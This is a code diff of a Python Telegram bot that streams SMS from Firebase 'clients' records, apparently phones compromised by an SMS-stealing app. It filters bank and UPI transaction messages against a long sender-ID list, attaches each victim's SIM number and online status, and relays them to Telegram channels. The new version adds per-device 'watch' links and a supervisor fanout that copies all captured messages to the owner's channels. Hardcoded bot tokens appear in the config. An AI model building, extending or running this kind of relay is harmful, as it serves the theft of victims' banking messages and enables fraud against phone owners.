@@ -1,8 +1,8 @@
 """
 ╔══════════════════════════════════════════════╗
-║   ARYAN WATCHER  v5.0 (FINAL)                ║
-║   SSE · Sender-ID Only · Auto-Learn          ║
-║   Unlimited Firebase · Broadcast · Backup     ║
+║   ARYAN WATCHER  v5.1 (FINAL)                ║
+║   Device Info · Watch · Supervisor Fanout    ║
+║   10k Optimized · New Premium Emoji          ║
 ║   Developed by @Aryan_babu99 (Aryan Babu)    ║
 ╚══════════════════════════════════════════════╝
 pip install aiogram==3.17.0 aiohttp>=3.10.0 uvloop orjson
@@ -42,7 +42,7 @@ log = logging.getLogger("AryanWatcher")
 # ══════════════════════════════════════════════
 #  CONFIG
 # ══════════════════════════════════════════════
-BOT_TOKEN      = os.getenv("BOT_TOKEN", "9057840481:AAH2yVxdB3Y_5wOXURwErsxLAuRDSuVDyfU")
+BOT_TOKEN      = os.getenv("BOT_TOKEN", "8511439874:AAHQj3JmwT4IltCkkHI5W-bahScT0aiBasQ")
 OWNER_ID       = 7949539794
 ADMIN_ID       = 8897775081
 OWNER_USERNAME = "@Aryan_babu99"
@@ -54,11 +54,14 @@ FORCE_CH_ID    = -1003223668976
 FORCE_CH_LINK  = "https://t.me/CIPHER889988"
 DATA_FILE      = "bot_data.json"
 
-DEDUP_WINDOW = 60
+DEDUP_WINDOW     = 60
+DEVICE_CACHE_TTL = 3600  # 1 hour
 ADMINS = {OWNER_ID, ADMIN_ID}
 
+_BOT_USERNAME = None  # set at startup
+
 # ══════════════════════════════════════════════
-#  CUSTOM EMOJI
+#  CUSTOM EMOJI IDs
 # ══════════════════════════════════════════════
 E_FIRE        = "6235628846855492222"
 E_HEART       = "6147617184479711380"
@@ -68,18 +71,20 @@ E_HAND        = "6235717714023814969"
 E_CALENDAR    = "6238042150324409739"
 E_GREEN_CHECK = "6111493206690499107"
 E_RED_BADGE   = "6147565374289220368"
-E_MONEY       = "6235628846855492222"
-E_PHONE       = "6235572922086331108"
-E_GLOBE       = "6235582469798630291"
-E_BELL        = "6235717714023814969"
-E_GEAR        = "6238042150324409739"
-E_CLOCK       = "6111493206690499107"
 E_CHART       = "6147565374289220368"
 E_TV          = "6147617184479711380"
 E_DIAMOND     = "6235628846855492222"
 E_ROCKET      = "6235572922086331108"
-E_BOLT        = "6235582469798630291"
+E_CLOCK       = "6111493206690499107"
 E_CROSS       = "6235717714023814969"
+
+# NEW PREMIUM EMOJI (user provided)
+E_BOLT  = "5456140674028019486"   # ⚡️
+E_CALL  = "5453965363286925977"   # 📞
+E_GLOBE = "4956560549287560231"   # 🌐
+E_PHONE = "6303247789761497187"   # 📱
+E_BANK  = "6302990448206022613"   # 🏦
+E_MONEY = "4958926882994127612"   # 💰
 
 def e(eid, fallback="🔥"):
     return f'<tg-emoji emoji-id="{eid}">{fallback}</tg-emoji>'
@@ -96,10 +101,34 @@ def collapse_footer():
     )
 
 # ══════════════════════════════════════════════
-#  BANK SENDER WHITELIST (600+)
+#  EMOJI MAP (replace emoji in bank SMS body)
+# ══════════════════════════════════════════════
+EMOJI_MAP = {
+    "⚡":  E_BOLT,
+    "⚡️": E_BOLT,
+    "📞":  E_CALL,
+    "🌐":  E_GLOBE,
+    "📱":  E_PHONE,
+    "🏦":  E_BANK,
+    "💰":  E_MONEY,
+}
+
+def replace_emojis_body(body_text):
+    """Returns (html_str, has_any_emoji)."""
+    escaped = html.escape(body_text)
+    has_emoji = False
+    for em, cid in EMOJI_MAP.items():
+        if em in escaped:
+            escaped = escaped.replace(em, e(cid, em))
+            has_emoji = True
+    return escaped, has_emoji
+
+# ══════════════════════════════════════════════
+#  BANK SENDERS — ONLY BANKS + BANKING APPS
+#  (insurance, mutual funds, government, market removed)
 # ══════════════════════════════════════════════
 BANK_SENDERS = {
-    # PUBLIC SECTOR
+    # PUBLIC SECTOR BANKS
     "SBIBNK", "SBIPSG", "SBIINB", "SBINNN", "SBINOT", "SBIOTP",
     "SBICRD", "SBIOLA", "MYSBIC", "SBICGV", "GOSBIC", "SBICHR",
     "SBIUPI", "SBISMS", "SBIALR", "SBITXN", "SBI", "SBICARD",
@@ -125,19 +154,19 @@ BANK_SENDERS = {
     "PSBSMS", "PSBBNK", "PSBOTP", "PSBUPI", "PSBTXN", "PSIB",
     "PSIBOTP", "PSIBTXN",
     "MAHB", "MAHBSMS", "MAHBOTP", "MAHBUPI", "MAHBTXN",
-    # PRIVATE
+    # PRIVATE BANKS
     "HDFCBK", "HDFCBN", "HDFCOTP", "HDFCUPI", "HDFCTXN", "HDFCALR",
-    "HDFCMF", "HDFCLI", "HDFCCR", "HDFCFS", "HDFC", "HDFCBKOTP",
+    "HDFCCR", "HDFCFS", "HDFC", "HDFCBKOTP",
     "ICICIB", "ICICIBK", "ICICIT", "ICICIOTP", "ICICIUPI", "ICICITXN",
-    "ICICIALR", "ICICICR", "ICICIMU", "ICICIPR",
+    "ICICIALR", "ICICICR",
     "AXISBK", "AXIS", "AXISOTP", "AXISUPI", "AXISTXN", "AXISALR",
-    "AXISCR", "AXISMF",
+    "AXISCR",
     "KOTAKB", "KOTAKS", "KOTAKOTP", "KOTAKUPI", "KOTAKTXN", "KOTAKALR",
-    "KOTAKCR", "KOTAKMF", "KKBK", "KKBKOTP", "KKBKTXN", "KKBKUPI",
+    "KOTAKCR", "KKBK", "KKBKOTP", "KKBKTXN", "KKBKUPI",
     "YESBNK", "YESBK", "YESOTP", "YESUPI", "YESTXN", "YESALR",
     "YESB", "YESBOTP", "YESBTXN",
     "IDFCFB", "IDFCBK", "IDFCTS", "IDFSIT", "IDFCOTP", "IDFCUPI",
-    "IDFCTXN", "IDFCALR", "IDFCMF", "IDFB", "IDFBOTP", "IDFBTXN",
+    "IDFCTXN", "IDFCALR", "IDFB", "IDFBOTP", "IDFBTXN",
     "FDRLBN", "FEDBK", "FEDOTP", "FEDUPI", "FEDTXN", "FEDALR",
     "FDRL", "FDRLOTP", "FDRLTXN",
     "INDUSB", "INDB", "INDUSOTP", "INDUSUPI", "INDUSALR",
@@ -155,7 +184,7 @@ BANK_SENDERS = {
     "CITIBK", "CITIOTP", "CITIUPI", "HSBCIN", "HSBCOTP", "HSBCUPI",
     "SCBANK", "SCBOTP", "SCBUPI", "DBOTP", "DBUPI",
     "BARCLY", "BARCLAYS",
-    # SMALL FINANCE
+    # SMALL FINANCE BANKS
     "AUBANK", "AUBL", "AUOTP", "AUUPI", "AUTXN", "AUBLOTP", "AUBLTXN",
     "UJJIVAN", "UJJIVN", "UJJOTP", "UJJUPI", "UJJIVNOTP",
     "EQUITAS", "EQOTP", "EQUPI", "EQUTS", "EQUTSOTP",
@@ -172,7 +201,7 @@ BANK_SENDERS = {
     "IPPBNK", "IPPBOTP", "IPPBUPI", "IPPB", "IPPBTXN",
     "NSDLPB", "NSDLOTP", "NSDLTXN", "FINOPB", "FINO", "FINOOTP", "FINOTXN",
     "ADITYAPB", "APBOTP",
-    # WALLETS
+    # WALLETS / FINTECH
     "ONECRD", "SLICEP", "LAZPAY", "JUPBNK", "CREDCP", "JUSBNK",
     "BHIMAP", "BHIM", "BHIMOTP", "PHONEPE", "PHONEP", "PPEOTP",
     "GPAY", "GOOGLEPAY", "GPAYOTP", "AMZPAY", "AMAZONPAY", "AMZOTP",
@@ -201,34 +230,12 @@ BANK_SENDERS = {
     "INDIASHL", "ISHL", "ISHLOTP", "RELIANCE", "RCL", "RCLOTP",
     "INDOSTAR", "INDOST", "INDOTP", "PIRAMALH", "PIRHFL", "PIRHOTP",
     "ADANIF", "ADNFOTP", "JIOFIN", "JIOF", "JIOFOTP",
-    # INSURANCE
-    "LICIND", "LIC", "LICOTP", "LICPRM", "UIICHO", "UIIC", "UIICOTP",
-    "HDFCLI", "HDFCL", "HLIOTP", "ICICIPR", "ICICIP", "IPRUOTP",
-    "SBILIFE", "SBIL", "SBLOTP", "MAXLIFE", "MAXL", "MAXLOTP",
-    "BAJAJAL", "BAJAJALL", "BALOTP", "TATAAIA", "TATAAI", "TAAOTP",
-    "KOTAKLF", "KOTL", "KLFOTP", "BIRLA", "BIRLASL", "BSLOTP",
-    "ADITYAB", "ABSLI", "ABSLOTP", "MHDIGI", "MAGMA", "MAGOTP",
-    "MAXBUP", "NIVAB", "NIVOTP", "STARHL", "STARH", "STAROTP",
-    "NIVA", "NIVABUPA", "NIVBOTP", "RELIANCEG", "RGL", "RGLOTP",
-    "AVIVA", "AVIVAOTP", "DHFL", "DHFLOTP",
-    # MUTUAL FUNDS
-    "HDFCMF", "HDFCMFOTP", "NAVIMF", "NAVI", "NAVOTP",
-    "DSPAMC", "DSP", "DSPOTP", "ICICIMF", "ICICIM", "IMFOTP",
-    "SBIMF", "SBIM", "AXISMF", "AXISM", "AMFOTP",
-    "KOTAKMF", "KOTM", "KMFOTP", "NIPPON", "NIPP", "NIPOTP",
-    "FRANKLIN", "FRANK", "FRKOTP", "UTIMF", "UTI", "UTIOTP",
-    "TATAMF", "TATAM", "TMFOTP", "ADITYABSL", "ABSL", "ABSLMF",
-    "MIRAE", "MIRAEOTP", "MOTILAL", "MOSL", "MOSLOTP",
-    "EDELWEISS", "EDEL", "EDELOTP", "PPFAS", "PPFASOTP",
-    "ZERODHA", "ZEROD", "ZEROTP", "GROWW", "GROWWOTP",
-    "UPSTOX", "UPSTX", "UPXOTP", "ANGEL", "ANGELOTP",
-    "5PAISA", "5PAISAOTP", "IIFL", "IIFLOTP",
     # CREDIT CARDS
     "SBICRD", "SBICGV", "SBICHR", "SBICARD", "HDFCCR", "HDFCCRD",
     "ICICICR", "ICICICRD", "AXISCR", "AXISCRD", "KOTAKCR", "KOTAKCRD",
     "YESCR", "YESCRD", "IDFCCR", "IDFCCRD", "AMEX", "AMEXOTP",
     "CITICR", "SCBCR", "RBLCR", "FEDCR", "BOBCRD", "BOBFSL",
-    # CO-OP / RRB / NPCI
+    # CO-OP / RRB
     "SRCB", "BCBM", "TJSB", "TJSBNK", "TJSBIB", "TJSBPM", "TJSBSB",
     "COSMOS", "COSMOSB", "COSB", "NKGSBK", "NKGSB", "MSBLPN",
     "SDCCBK", "BCUBHO", "SVCB", "SVCX", "SVSX", "KJSB",
@@ -266,15 +273,11 @@ BANK_SENDERS = {
     "JKGB", "JKGBOTP", "CGGB", "CGGBOTP", "GGB", "GGBOTP",
     "JGB", "JGBOTP", "SGB", "SGBOTP", "VGB", "VGBOTP",
     "DGB", "DGBOTP",
+    # PAYMENT NETWORKS (for UPI/NEFT transaction SMS)
     "NPCI", "NPCIOTP", "NPCIUPI", "UPI", "UPIOTP", "UPITXN",
     "IMPS", "IMPSOTP", "IMPSTXN", "NEFT", "NEFTOTP", "NEFTTXN",
     "RTGS", "RTGSOTP", "RTGSTXN", "BHARATQR", "BHARATBILL",
-    "AEPS", "AEPSOTP", "RUPAY", "RUPAYOTP", "VISA", "VISAOTP",
-    "MASTERCARD", "MASTERCARDOTP", "MAESTRO", "MAESTROOTP",
-    "NFS", "NFSOTP", "EPFO", "EPFOOTP", "PPF", "PPFOTP",
-    "NPS", "NPSOTP", "GSTN", "GSTNOTP", "TRACES", "TRACESOTP",
-    "CDSL", "CDSLOTP", "CAMS", "CAMSOTP", "KARVY", "KARVYOTP",
-    "KFINTECH", "KFINOTP", "LINKDIN", "LINKDINOTP",
+    "AEPS", "AEPSOTP",
 }
 
 # ══════════════════════════════════════════════
@@ -294,9 +297,6 @@ STRONG_BANK_KW = re.compile(
     re.I,
 )
 
-# ══════════════════════════════════════════════
-#  OTP / PROMO / SCAM REJECT
-# ══════════════════════════════════════════════
 REJECT_KW = re.compile(
     r"(?:otp|one.?time|verification code|promo|cashback offer|offer|discount|"
     r"login|new login|shipped|delivered|order|bill due|statement|"
@@ -308,9 +308,6 @@ REJECT_KW = re.compile(
     re.I,
 )
 
-# ══════════════════════════════════════════════
-#  AUTO-LEARN
-# ══════════════════════════════════════════════
 NON_BANK_DLT = {
     "AMZN", "AMAZON", "FLPKRT", "SWIGGY", "ZOMATO", "UBER", "OLA",
     "MYNTRA", "AJIO", "NYKAA", "MEESHO", "IRCTC", "DMART",
@@ -422,12 +419,15 @@ def is_bank_sms(sender_id, sender_number, body, d):
     return False, f"sender {clean_sid} not whitelisted"
 
 # ══════════════════════════════════════════════
-#  IN-MEMORY STORAGE (fixes concurrency — unlimited firebase)
+#  IN-MEMORY STORAGE (unlimited firebase, concurrent-safe)
 # ══════════════════════════════════════════════
 _DEF = {
     "bot_on": True, "users": {}, "fb_log_seen": [],
     "banned": [], "admins": [OWNER_ID, ADMIN_ID],
     "dynamic_senders": [],
+    "device_cache": {},      # dev_id -> {phone, model, online, ts}
+    "watch_hashes": {},      # hash -> {fb_url, dev_id, ts}
+    "global_dedup": {},      # "fb_url|dev_id" -> {fp: ts}
 }
 _DATA = None
 
@@ -470,13 +470,13 @@ def usr(uid, d):
     if k not in d["users"]:
         d["users"][k] = {
             "firebases": [], "channels": [], "seen_msgs": {}, "username": "",
-            "debug": False,
+            "debug": False, "watching": {},
             "stats": {"sent": 0, "rejected": 0, "today": 0, "date": ""},
         }
     u = d["users"][k]
     u.setdefault("firebases", []); u.setdefault("channels", [])
     u.setdefault("seen_msgs", {}); u.setdefault("username", "")
-    u.setdefault("debug", False)
+    u.setdefault("debug", False); u.setdefault("watching", {})
     u.setdefault("stats", {"sent": 0, "rejected": 0, "today": 0, "date": ""})
     return u
 
@@ -484,7 +484,7 @@ def is_admin(uid, d):
     return uid in ADMINS or uid in d.get("admins", [])
 
 # ══════════════════════════════════════════════
-#  SESSION + ERROR
+#  SESSION + ERROR REPORT
 # ══════════════════════════════════════════════
 _session = None
 _error_rate = {}
@@ -527,6 +527,31 @@ def _dev_online(dd):
     if dd.get("isOnline") or dd.get("online"): return True
     if dd.get("status") in ("online", "active"): return True
     return False
+
+# ══════════════════════════════════════════════
+#  DEVICE CACHE (phone, model, online)
+# ══════════════════════════════════════════════
+async def get_device_info_cached(fb_url, dev_id, d):
+    cache = d.get("device_cache", {}).get(dev_id)
+    now = time.time()
+    if cache and now - cache.get("ts", 0) < DEVICE_CACHE_TTL:
+        return cache
+    session = get_session()
+    dev = await fb_get(session, fb_url, f"/clients/{dev_id}.json")
+    if not dev:
+        return {"phone": "—", "model": "—", "online": False, "ts": now}
+    phone = "—"
+    sims = dev.get("sims", [])
+    if isinstance(sims, list) and len(sims) > 0 and isinstance(sims[0], dict):
+        phone = sims[0].get("phoneNumber", "—") or "—"
+    info = {
+        "phone": phone,
+        "model": dev.get("modelName", "—"),
+        "online": _dev_online(dev),
+        "ts": now,
+    }
+    d.setdefault("device_cache", {})[dev_id] = info
+    return info
 
 # ══════════════════════════════════════════════
 #  SSE STREAM
@@ -574,14 +599,15 @@ async def handle_sse_chunk(bot, uid, fb_url, chunk):
     path = payload.get("path", "/")
     data = payload.get("data")
     if not data: return
-    if "message" in path.lower() or "sms" in path.lower():
+    path_lower = path.lower()
+    if "message" in path_lower or "sms" in path_lower:
         await process_message_event(bot, uid, fb_url, path, data)
 
+# ══════════════════════════════════════════════
+#  MESSAGE PROCESSOR (global dedup + fanout)
+# ══════════════════════════════════════════════
 async def process_message_event(bot, uid, fb_url, path, data):
     d = load()
-    u = usr(uid, d)
-    if not u["channels"]: return
-
     parts = [p for p in path.split("/") if p]
     dev_id, store = "unknown", "msg"
     if "clients" in parts:
@@ -591,9 +617,6 @@ async def process_message_event(bot, uid, fb_url, path, data):
     elif parts:
         dev_id = parts[0]
         if len(parts) > 1: store = parts[1]
-
-    seen_key = f"{dev_id}:{store}"
-    seen = u["seen_msgs"].setdefault(seen_key, {})
 
     msgs = {}
     if isinstance(data, dict):
@@ -606,9 +629,8 @@ async def process_message_event(bot, uid, fb_url, path, data):
             msgs[mid] = data
         else: msgs = data
 
-    changed = False
-    learned_any = False
     now_ts = int(time.time())
+    changed = False
 
     for mid, md in msgs.items():
         if not isinstance(md, dict): continue
@@ -619,18 +641,26 @@ async def process_message_event(bot, uid, fb_url, path, data):
 
         ts = md.get("timestamp") or md.get("time") or md.get("date") or md.get("receivedAt") or ""
         fp_raw = f"{mid}|{body}"
-        body_fp = hashlib.md5(fp_raw.encode("utf-8")).hexdigest()[:16]
-        if body_fp in seen:
-            last_seen = seen[body_fp]
-            if isinstance(last_seen, int) and (now_ts - last_seen) < DEDUP_WINDOW:
-                continue
-        seen[body_fp] = now_ts
+        fp = hashlib.md5(fp_raw.encode("utf-8")).hexdigest()[:16]
+
+        # GLOBAL DEDUP — first stream to see it processes, others skip
+        global_key = f"{fb_url}|{dev_id}"
+        gseen = d.setdefault("global_dedup", {}).setdefault(global_key, {})
+        if fp in gseen and (now_ts - gseen[fp]) < DEDUP_WINDOW:
+            continue
+        gseen[fp] = now_ts
         changed = True
 
+        # Cap global dedup
+        if len(gseen) > 3000:
+            items = sorted(gseen.items(), key=lambda x: x[1] if isinstance(x[1], int) else 0)
+            for k, _ in items[:1500]: gseen.pop(k, None)
+
+        # Extract sender
         sender_id, sender_number = extract_sender_full(md, body)
         is_bank, reason = is_bank_sms(sender_id, sender_number, body, d)
-        if is_bank and reason.startswith("auto_learned:"): learned_any = True
 
+        # Timestamp string
         ts_str = "—"
         if ts:
             try:
@@ -639,72 +669,138 @@ async def process_message_event(bot, uid, fb_url, path, data):
                 ts_str = datetime.fromtimestamp(t).strftime("%d/%m/%Y %H:%M:%S")
             except Exception: ts_str = str(ts)
 
+        # Device info (phone + online)
+        dev_info = await get_device_info_cached(fb_url, dev_id, d)
+
         safe_body = html.escape(body)
         safe_sid  = html.escape(sender_id or "—")
         safe_snum = html.escape(sender_number or "—")
         safe_dev  = html.escape(dev_id)
         safe_fb   = html.escape(fb_url)
+        safe_phone = html.escape(dev_info.get("phone", "—"))
+        online_icon = "🟢 Online" if dev_info.get("online") else "🔴 Offline"
 
+        # ─── REJECTED (debug) ───
         if not is_bank:
-            if u.get("debug"):
+            # Only users with debug ON, who have this FB
+            for uid_str, uu in d["users"].items():
+                try: tuid = int(uid_str)
+                except: continue
+                if fb_url not in uu.get("firebases", []): continue
+                if not uu.get("debug"): continue
                 text = (
                     f"❌ <b>REJECTED</b> ({html.escape(reason)})\n"
                     "━━━━━━━━━━━━━━━━━━━\n"
                     f"{e(E_CLOCK, '🕐')} <b>Time</b> : {ts_str}\n"
                     f"{e(E_PHONE, '📱')} <b>Device</b> : <code>{safe_dev}</code>\n"
+                    f"{e(E_CALL, '📞')} <b>Number</b> : <code>{safe_phone}</code>\n"
                     f"{e(E_GLOBE, '🌐')} <b>Firebase</b> : <code>{safe_fb}</code>\n"
                     "━━━━━━━━━━━━━━━━━━━\n"
-                    f"🏦 <b>Sender ID</b> : <code>{safe_sid}</code>\n"
-                    f"📞 <b>Sender</b> : <code>{safe_snum}</code>\n"
+                    f"{e(E_BANK, '🏦')} <b>Sender ID</b> : <code>{safe_sid}</code>\n"
+                    f"{e(E_CALL, '📞')} <b>Sender</b> : <code>{safe_snum}</code>\n"
                     "━━━━━━━━━━━━━━━━━━━\n"
                     f"{e(E_BOLT, '⚡')} <b>SMS</b> :\n<code>{safe_body}</code>\n"
                     "━━━━━━━━━━━━━━━━━━━\n"
                     f"{e(E_DIAMOND, '💎')} <b>{BOT_NAME}</b> • <i>{DEVELOPED_BY}</i>"
                 )
-                for ch in u["channels"]:
+                for ch in uu.get("channels", []):
                     try:
                         await bot.send_message(ch["id"], text, parse_mode="HTML")
                         await asyncio.sleep(0.3)
                     except Exception: pass
-                u["stats"]["rejected"] = u["stats"].get("rejected", 0) + 1
+                uu["stats"]["rejected"] = uu["stats"].get("rejected", 0) + 1
             continue
+
+        # ─── ACCEPTED BANK SMS ───
+        # Body render with premium emoji replacement
+        body_escaped, has_emoji = replace_emojis_body(body)
+        if has_emoji:
+            body_render = f"<blockquote>{body_escaped}</blockquote>"
+        else:
+            body_render = f"<code>{body_escaped}</code>"
+
+        # Generate watch hash
+        watch_hash = hashlib.md5(f"{fb_url}|{dev_id}".encode()).hexdigest()[:16]
+        wh_data = d.setdefault("watch_hashes", {})
+        if watch_hash not in wh_data:
+            wh_data[watch_hash] = {"fb_url": fb_url, "dev_id": dev_id, "ts": now_ts}
+            # Cap
+            if len(wh_data) > 1000:
+                items = sorted(wh_data.items(), key=lambda x: x[1]["ts"])[:len(wh_data)-1000]
+                for k, _ in items: wh_data.pop(k, None)
 
         text = (
             f"{e(E_MONEY, '💰')} <b>BANK TRANSACTION</b>\n"
             "━━━━━━━━━━━━━━━━━━━\n"
             f"{e(E_CLOCK, '🕐')} <b>Time</b> : {ts_str}\n"
             f"{e(E_PHONE, '📱')} <b>Device</b> : <code>{safe_dev}</code>\n"
+            f"{e(E_CALL, '📞')} <b>Number</b> : <code>{safe_phone}</code>\n"
+            f"{e(E_BOLT, '⚡')} <b>Status</b> : {online_icon}\n"
             f"{e(E_GLOBE, '🌐')} <b>Firebase</b> : <code>{safe_fb}</code>\n"
             "━━━━━━━━━━━━━━━━━━━\n"
-            f"🏦 <b>Sender ID</b> : <code>{safe_sid}</code>\n"
-            f"📞 <b>Sender</b> : <code>{safe_snum}</code>\n"
+            f"{e(E_BANK, '🏦')} <b>Sender ID</b> : <code>{safe_sid}</code>\n"
+            f"{e(E_CALL, '📞')} <b>Sender</b> : <code>{safe_snum}</code>\n"
             "━━━━━━━━━━━━━━━━━━━\n"
-            f"{e(E_BOLT, '⚡')} <b>SMS</b> :\n<code>{safe_body}</code>\n"
+            f"{e(E_BOLT, '⚡')} <b>SMS</b> :\n"
+            f"{body_render}\n"
             "━━━━━━━━━━━━━━━━━━━\n"
             f"{collapse_footer()}"
         )
-        if u.get("debug"):
-            text += f"\n🔍 <i>Match: {html.escape(reason)}</i>"
 
-        for ch in u["channels"]:
+        # Watch button
+        kb = None
+        if _BOT_USERNAME:
+            watch_url = f"https://t.me/{_BOT_USERNAME}?start=watch_{watch_hash}"
+            kb = InlineKeyboardMarkup().add(
+                InlineKeyboardButton("📩 Show new messages", url=watch_url)
+            )
+
+        # ─── FANOUT ───
+        # 1. All users who have this FB (their channels)
+        target_channels = {}
+        for uid_str, uu in d["users"].items():
+            if fb_url in uu.get("firebases", []):
+                for ch in uu.get("channels", []):
+                    cid = ch.get("id")
+                    if cid: target_channels[cid] = ch
+
+        # 2. Supervisor: admin/owner channels (even if they don't have this FB)
+        supervisor_ids = {OWNER_ID, ADMIN_ID} | set(d.get("admins", []))
+        for sid in supervisor_ids:
+            sid_u = usr(sid, d)
+            for ch in sid_u.get("channels", []):
+                cid = ch.get("id")
+                if cid and cid not in target_channels:
+                    target_channels[cid] = ch
+
+        # 3. Send to all unique channels
+        for ch_id in target_channels:
             try:
-                await bot.send_message(ch["id"], text, parse_mode="HTML")
+                await bot.send_message(ch_id, text, parse_mode="HTML", reply_markup=kb)
                 await asyncio.sleep(0.3)
-            except Exception as ex: log.warning(f"channel {ch.get('id')} err: {ex}")
+            except Exception as ex:
+                log.warning(f"channel {ch_id} err: {ex}")
 
-        u["stats"]["sent"] = u["stats"].get("sent", 0) + 1
+        # 4. Watching users — send to DM
+        for uid_str, uu in d["users"].items():
+            for wh, wd in uu.get("watching", {}).items():
+                if wd.get("fb_url") == fb_url and wd.get("dev_id") == dev_id:
+                    try:
+                        await bot.send_message(int(uid_str), text, parse_mode="HTML", reply_markup=kb)
+                    except Exception: pass
+                    break
+
+        # Stats (per user with this FB)
         today = datetime.now().strftime("%Y-%m-%d")
-        if u["stats"].get("date") != today:
-            u["stats"]["date"] = today; u["stats"]["today"] = 0
-        u["stats"]["today"] += 1
+        for uid_str, uu in d["users"].items():
+            if fb_url in uu.get("firebases", []):
+                uu["stats"]["sent"] = uu["stats"].get("sent", 0) + 1
+                if uu["stats"].get("date") != today:
+                    uu["stats"]["date"] = today; uu["stats"]["today"] = 0
+                uu["stats"]["today"] += 1
 
     if changed:
-        if len(seen) > 3000:
-            items = sorted(seen.items(), key=lambda x: x[1] if isinstance(x[1], int) else 0)
-            for k, _ in items[:1500]: seen.pop(k, None)
         save(d)
-    if learned_any:
-        log.info(f"[AUTO-LEARN] dynamic: {len(d.get('dynamic_senders', []))}")
 
 def ensure_stream(bot, uid, fb_url, session):
     key = (uid, fb_url)
@@ -724,8 +820,8 @@ class S(StatesGroup):
     ch_input = State()
     broadcast_msg = State()
     bcast_target = State()
+    rmfb_input = State()
 
-# ⚠️ Target buttons NOT here — broadcast fix
 KNOWN_BUTTONS = {
     "🔥 Add Firebase", "📡 Add Channel",
     "📋 My Firebase", "📺 My Channels",
@@ -860,6 +956,19 @@ async def cb_handler(cb: CallbackQuery, bot: Bot):
     data = cb.data or ""
     d = load(); u = usr(uid, d)
     try:
+        # ─── UNWATCH ───
+        if data.startswith("unwatch:"):
+            wh = data[8:]
+            if wh in u.get("watching", {}):
+                del u["watching"][wh]
+                save(d)
+                await cb.answer("✅ Stopped")
+                try: await cb.message.edit_text("⏹ <b>Stopped watching.</b>", parse_mode="HTML")
+                except: pass
+            else:
+                await cb.answer("Not watching")
+            return
+
         if data.startswith("rm_fb:"):
             try: idx = int(data[6:])
             except Exception: await cb.answer("Invalid button"); return
@@ -874,7 +983,8 @@ async def cb_handler(cb: CallbackQuery, bot: Bot):
                         lines = [f"{i+1}. <code>{html.escape(x)}</code>" for i, x in enumerate(u["firebases"][:show])]
                         note = ""
                         if total > show:
-                            note = f"\n━━━━━━━━━━━━━━━━━━━\nℹ️ Showing first {show} of {total}\nUse /rmfb <number> to remove any\n"
+                            note = (f"\n━━━━━━━━━━━━━━━━━━━\nℹ️ Showing first {show} of {total}\n"
+                                    f"Use /rmfb &lt;number or URL&gt; to remove\n")
                         else: note = "\n━━━━━━━━━━━━━━━━━━━\n"
                         await cb.message.edit_text(
                             f"{e(E_FIRE, '🔥')} <b>MY FIREBASES ({total})</b>\n"
@@ -928,6 +1038,7 @@ async def cb_handler(cb: CallbackQuery, bot: Bot):
             total_fb = sum(len(uu.get("firebases", [])) for uu in d["users"].values())
             total_ch = sum(len(uu.get("channels", [])) for uu in d["users"].values())
             total_sent = sum(uu.get("stats", {}).get("sent", 0) for uu in d["users"].values())
+            watching_count = sum(len(uu.get("watching", {})) for uu in d["users"].values())
             try:
                 await cb.message.edit_text(
                     f"📊 <b>GLOBAL STATS</b>\n"
@@ -936,6 +1047,7 @@ async def cb_handler(cb: CallbackQuery, bot: Bot):
                     f"🔥 Firebases : {total_fb}\n"
                     f"📺 Channels : {total_ch}\n"
                     f"💬 Sent : {total_sent}\n"
+                    f"👀 Watching : {watching_count}\n"
                     f"⚡ Streams : {len(_stream_tasks)}\n"
                     f"🏦 Learned senders : {len(d.get('dynamic_senders', []))}",
                     parse_mode="HTML")
@@ -956,26 +1068,69 @@ async def cb_handler(cb: CallbackQuery, bot: Bot):
         except Exception: pass
 
 # ══════════════════════════════════════════════
-#  /start
+#  /start (handles watch_HASH + normal)
 # ══════════════════════════════════════════════
 @R.message(Command("start"))
 async def cmd_start(msg: Message, state: FSMContext, bot: Bot):
     await state.clear()
     uid = msg.from_user.id; d = load()
-    if not d.get("bot_on", True) and not is_admin(uid, d):
-        await msg.answer("🔴 Bot is currently OFF. Contact admin."); return
+    text = msg.text or ""
+
     if uid in d.get("banned", []):
         await msg.answer("🚫 You are banned."); return
+
+    if not d.get("bot_on", True) and not is_admin(uid, d):
+        await msg.answer("🔴 Bot is currently OFF. Contact admin."); return
+
     if not await check_joined(bot, uid):
         await msg.answer("🔒 <b>ACCESS DENIED</b>\n\nJoin our channel first:\n"
                          f"👉 {FORCE_CH_LINK}\n\nThen /start again.", parse_mode="HTML"); return
-    u = usr(uid, d); u["username"] = msg.from_user.username or ""; save(d)
+
+    u = usr(uid, d)
+    u["username"] = msg.from_user.username or ""
+
+    # ─── WATCH HANDLER ───
+    parts = text.split()
+    if len(parts) >= 2 and parts[1].startswith("watch_"):
+        wh = parts[1][6:]
+        wh_data = d.get("watch_hashes", {}).get(wh)
+        if not wh_data:
+            await msg.answer("❌ <b>Invalid or expired watch link.</b>", parse_mode="HTML"); return
+        fb_url = wh_data["fb_url"]
+        dev_id = wh_data["dev_id"]
+        if fb_url not in u.get("firebases", []):
+            await msg.answer(
+                "❌ <b>You don't have access to this device.</b>\n\n"
+                f"Add this Firebase first:\n<code>{html.escape(fb_url)}</code>",
+                parse_mode="HTML"); return
+        if wh in u.get("watching", {}):
+            await msg.answer("👀 You're already watching this device."); return
+
+        u.setdefault("watching", {})[wh] = {
+            "fb_url": fb_url, "dev_id": dev_id, "ts": time.time(),
+        }
+        save(d)
+        kb = InlineKeyboardMarkup().add(
+            InlineKeyboardButton("⏹ Stop Watching", callback_data=f"unwatch:{wh}")
+        )
+        await msg.answer(
+            f"👀 <b>Now Watching Device</b>\n"
+            "━━━━━━━━━━━━━━━━━━━\n"
+            f"{e(E_PHONE, '📱')} <b>Device</b> : <code>{html.escape(dev_id)}</code>\n"
+            f"{e(E_GLOBE, '🌐')} <b>Firebase</b> : <code>{html.escape(fb_url)}</code>\n"
+            "━━━━━━━━━━━━━━━━━━━\n"
+            "📩 All new SMS from this device will be sent here.",
+            parse_mode="HTML", reply_markup=kb)
+        return
+
+    save(d)
     await msg.answer(
         f"{e(E_DIAMOND, '💎')} <b>{BOT_NAME}</b>\n"
         "━━━━━━━━━━━━━━━━━━━\n"
         f"👤 <b>User</b> : @{msg.from_user.username or uid}\n"
         f"{e(E_FIRE, '🔥')} <b>Firebase</b> : {len(u['firebases'])}\n"
         f"{e(E_TV, '📺')} <b>Channels</b> : {len(u['channels'])}\n"
+        f"👀 <b>Watching</b> : {len(u.get('watching', {}))}\n"
         "━━━━━━━━━━━━━━━━━━━\n" + collapse_footer(),
         parse_mode="HTML", reply_markup=kb_main(uid, d))
 
@@ -1006,27 +1161,63 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
